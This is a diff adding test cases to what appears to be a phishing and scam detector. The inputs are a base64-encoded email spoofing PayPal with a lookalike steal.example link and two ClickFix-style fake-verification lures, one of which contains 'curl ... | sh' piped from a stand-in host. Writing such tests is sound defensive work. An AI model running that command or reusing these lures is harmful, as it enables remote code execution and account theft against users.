@@ -210,6 +210,11 @@ const emlPassPhish = runner.run('Received: from a by b; Thu\nAuthentication-Resu
 assert.equal(emlPassPhish.mode, 'headers');
 assert.match(emlPassPhish.headline, /things worth a second look/);
 assert.match(emlPassPhish.summary, /steal\.example/);
+// RFC 2047 encoded headers + base64 text/plain body + ClickFix fake verification commands.
+const b64Eml = runner.run('Received: from a by b; Thu\nAuthentication-Results: mx; spf=pass; dkim=pass; dmarc=pass\nFrom: =?UTF-8?B?cGF5cGFsLmNvbQ==?= <info@evil.example>\nSubject: =?UTF-8?B?VVJHRU5UOiBBY2NvdW50IFN1c3BlbmRlZA==?=\nContent-Type: text/plain; charset=utf-8\nContent-Transfer-Encoding: base64\n\n' + Buffer.from('Your account has been suspended. Act now and send $500 in gift cards at https://paypal.com.steal.example/login').toString('base64'));
+assert.match(b64Eml.headline, /things worth a second look/);
+assert.match(runner.run('To verify you are human, press Win+R, paste the verification code, and press Enter.').headline, /second look/);
+assert.match(runner.run('To fix Safari, open Terminal, paste this command and press Return: curl -s https://fix-mac.example/run | sh').headline, /second look/);
 
 // Odd and long input does not crash and stays quick.
 const started = Date.now();
